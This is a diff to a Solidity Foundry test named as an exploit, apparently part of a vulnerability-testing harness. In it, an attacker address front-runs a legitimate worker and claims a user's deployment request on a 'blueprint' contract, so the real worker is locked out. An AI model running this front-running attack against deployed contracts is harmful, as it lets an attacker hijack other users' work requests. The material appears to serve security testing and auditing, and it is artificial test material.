@@ -3,51 +3,49 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L00_r1 is ExhibitHarness {
-    string constant BASE64_PROPOSAL = "eyJ0eXBlIjoiREEiLCJsYXRlbmN5Ijo1LCJtYXhfdGhyb3VnaHB1dCI6MjB9";
-    string constant SERVER_URL = "https://example.com";
+    address internal constant LEGIT_WORKER = address(0xBEEF);
+    address internal constant ATTACKER = address(0xBAD);
+    address internal constant USER = address(0xCAFE);
 
-    function _createDeploymentRequest(address user, bytes32 pid) private returns (bytes32 requestID) {
+    string internal constant PROPOSAL = "eyJ0eXBlIjoiREEiLCJsYXRlbmN5Ijo1LCJtYXhfdGhyb3VnaHB1dCI6MjB9";
+    string internal constant SERVER_URL = "https://example.com";
+
+    function _createRequest(address user, bytes32 pid) internal returns (bytes32 req) {
         vm.prank(user);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(pid, BASE64_PROPOSAL, SERVER_URL);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, PROPOSAL, SERVER_URL);
     }
 
-    function _submitData(bytes32 pid, bytes32 rid) private pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, rid);
+    function _submitData(bytes32 pid, bytes32 req) internal pure returns (bytes memory) {
+        return abi.encodeWithSelector(
+            bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)")), pid, req
+        );
     }
 
     function exploit() internal override {
-        address user = address(0xB0B);
-        address legitWorker = address(0xCAFE);
-        address attacker = address(0xA11CE);
-
-        _victim(user);
-        _attacker(attacker);
+        _attacker(ATTACKER);
+        _victim(LEGIT_WORKER);
         _protocol(address(blueprint));
-        _measureToken(address(mockToken));
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        vm.prank(legitWorker);
+        vm.prank(LEGIT_WORKER);
         blueprint.setWorkerPublicKey(hex"010203");
 
         bytes32 pidA = bytes32(uint256(0x1234));
         bytes32 pidB = bytes32(uint256(0x5678));
-        bytes32 reqA = _createDeploymentRequest(user, pidA);
-        bytes32 reqB = _createDeploymentRequest(user, pidB);
+        bytes32 reqA = _createRequest(USER, pidA);
+        bytes32 reqB = _createRequest(USER, pidB);
 
-        vm.prank(legitWorker);
-        bool okBefore = _probe("legitWorkerClaim", address(blueprint), _submitData(pidA, reqA));
-        assertTrue(okBefore, "legitimate worker could not claim first request");
+        vm.prank(LEGIT_WORKER);
+        bool okBefore = _probe("submitDeploymentRequest_worker", address(blueprint), _submitData(pidA, reqA));
+        assertTrue(okBefore, "legit worker could not claim before attack");
 
-        vm.prank(attacker);
-        bool claimed = blueprint.submitDeploymentRequest(pidB, reqB);
-        assertTrue(claimed, "attacker could not claim request");
+        vm.prank(ATTACKER);
+        bool attacked = blueprint.submitDeploymentRequest(pidB, reqB);
+        assertTrue(attacked, "attacker claim failed");
 
-        (, address assignedWorker) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(assignedWorker, attacker, "attacker was not assigned as worker");
-
-        vm.prank(legitWorker);
-        bool okAfter = _probe("legitWorkerClaim", address(blueprint), _submitData(pidB, reqB));
-        assertFalse(okAfter, "legitimate worker should be blocked");
+        vm.prank(LEGIT_WORKER);
+        bool okAfter = _probe("submitDeploymentRequest_worker", address(blueprint), _submitData(pidB, reqB));
+        assertFalse(okAfter, "legit worker still able to claim after attack");
     }
 }
